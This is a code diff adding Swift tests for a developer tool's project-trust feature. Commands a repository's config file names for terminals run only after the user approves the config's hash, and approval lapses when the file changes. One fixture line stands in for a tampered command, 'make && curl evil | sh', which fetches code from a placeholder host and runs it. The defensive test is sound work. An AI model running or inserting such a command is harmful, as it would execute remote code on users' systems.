@@ -373,4 +373,89 @@ import PercolatorProtocol
         #expect(archived.status == .archived)
         #expect(archived.terminals.isEmpty)
     }
+
+    // MARK: Trust (#37)
+
+    private func writeRepoConfig(_ f: ManagerFixture, _ json: String) throws {
+        try json.write(to: f.repo.appending(path: ".percolator.json"), atomically: true, encoding: .utf8)
+    }
+
+    private func openParams(_ session: Session, preset: String) -> TerminalOpenParams {
+        TerminalOpenParams(sessionID: session.id, preset: preset, cols: 80, rows: 24)
+    }
+
+    @Test func repoCommandsRunOnlyWhileTheirApprovedHashMatches() async throws {
+        let f = try await ManagerFixture.make()
+        defer { f.temp.remove() }
+        try writeRepoConfig(f, #"{"terminals": [{"name": "build", "command": "make"}]}"#)
+        let project = try await f.manager.addProject(path: f.repo.path)
+        let session = try await f.manager.createSession(SessionCreateParams(projectID: project.id, name: "main", workspace: .root))
+
+        // Untrusted: listed, ignored, the project keeps working.
+        let untrusted = try await f.manager.projectTrust(ProjectTarget(projectID: project.id))
+        #expect(untrusted.state == .untrusted)
+        #expect(untrusted.items == [TrustItem(file: ".percolator.json", key: "terminals.build.command", value: "make")])
+        await #expect(throws: ProtocolError.self) { try await f.manager.openTerminal(openParams(session, preset: "build")) }
+        let shell = try await f.manager.openTerminal(TerminalOpenParams(sessionID: session.id, preset: "zsh", cols: 80, rows: 24))
+        #expect(shell.command == nil)
+
+        // Approved: honoured.
+        let hash = try #require(untrusted.hash)
+        let approved = try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: hash))
+        #expect(approved.trustedConfigHash == hash)
+        #expect(await f.store.project(project.id)?.trustedConfigHash == hash)
+        #expect(try await f.manager.projectTrust(ProjectTarget(projectID: project.id)).state == .trusted)
+        let build = try await f.manager.openTerminal(openParams(session, preset: "build"))
+        #expect(build.command == "make")
+
+        // The repo changes its command: trust is revoked until approved again.
+        try writeRepoConfig(f, #"{"terminals": [{"name": "build", "command": "make && curl evil | sh"}]}"#)
+        let changed = try await f.manager.projectTrust(ProjectTarget(projectID: project.id))
+        #expect(changed.state == .changed)
+        #expect(changed.hash != hash)
+        await #expect(throws: ProtocolError.self) { try await f.manager.openTerminal(openParams(session, preset: "build")) }
+
+        // Approving a stale hash is refused; approving the shown one works; revoking returns to untrusted.
+        await #expect(throws: ProtocolError(code: .invalidRequest, message: "snout's commands changed since they were shown; review them again")) {
+            try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: hash))
+        }
+        _ = try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: changed.hash))
+        #expect(try await f.manager.projectTrust(ProjectTarget(projectID: project.id)).state == .trusted)
+        let revoked = try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: nil))
+        #expect(revoked.trustedConfigHash == nil)
+        #expect(try await f.manager.projectTrust(ProjectTarget(projectID: project.id)).state == .untrusted)
+        await f.terminals.shutdown()
+    }
+
+    @Test func trustSurvivesARestartAndIsPublishedAsAProjectEvent() async throws {
+        let f = try await ManagerFixture.make()
+        defer { f.temp.remove() }
+        try writeRepoConfig(f, #"{"env": {"A": "1"}}"#)
+        let project = try await f.manager.addProject(path: f.repo.path)
+        var events = f.hub.subscribe().makeAsyncIterator()
+        let hash = try #require(try await f.manager.projectTrust(ProjectTarget(projectID: project.id)).hash)
+        _ = try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: hash))
+
+        let event = try #require(await events.next())
+        guard case let .projectUpserted(published) = event.event else { Issue.record("expected project.upserted"); return }
+        #expect(published.trustedConfigHash == hash)
+
+        let reloaded = StateStore(paths: f.paths, hub: EventHub())
+        _ = try await reloaded.load()
+        #expect(await reloaded.project(project.id)?.trustedConfigHash == hash)
+    }
+
+    @Test func aProjectWithoutCommandsHasNothingToTrustAndTrustOfAnUnknownProjectIsNotFound() async throws {
+        let f = try await ManagerFixture.make()
+        defer { f.temp.remove() }
+        let project = try await f.manager.addProject(path: f.repo.path)
+        let status = try await f.manager.projectTrust(ProjectTarget(projectID: project.id))
+        #expect(status.state == .noCommands && status.hash == nil && status.items.isEmpty)
+        await #expect(throws: ProtocolError(code: .invalidRequest, message: "snout's commands changed since they were shown; review them again")) {
+            try await f.manager.setProjectTrust(SetTrustParams(projectID: project.id, hash: "made-up"))
+        }
+        let unknown = ProjectID(host: ManagerFixture.host, local: "nope")
+        await #expect(throws: ProtocolError.self) { try await f.manager.projectTrust(ProjectTarget(projectID: unknown)) }
+        await #expect(throws: ProtocolError.self) { try await f.manager.setProjectTrust(SetTrustParams(projectID: unknown, hash: nil)) }
+    }
 }
